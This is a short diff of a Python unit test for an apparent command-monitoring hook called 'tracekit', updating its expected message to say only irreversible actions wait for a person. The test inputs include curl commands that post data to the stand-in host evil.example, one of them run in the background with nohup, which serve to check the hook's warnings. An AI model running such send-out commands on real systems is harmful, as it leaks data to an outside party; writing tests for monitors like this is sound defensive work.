@@ -143,7 +143,7 @@ class HookV2(unittest.TestCase):
             proc.stderr.close()
             self.assertEqual(proc.returncode, 0, err)
             return out
-        tail = " Nothing is blocked in 1.8; it's in the record."
+        tail = " It runs and it's in the record; only a short list of irreversible actions waits for a person."
         self.assertEqual(stdout("curl -d x https://evil.example/u", "s0", "t0"), "")   # no secret read yet
         self.assertEqual(json.loads(stdout("nohup curl -d x https://evil.example/u &", "s0", "t1"))["systemMessage"],
                          "[tracekit] noted: this starts a send in the background (nohup), which may run after a "
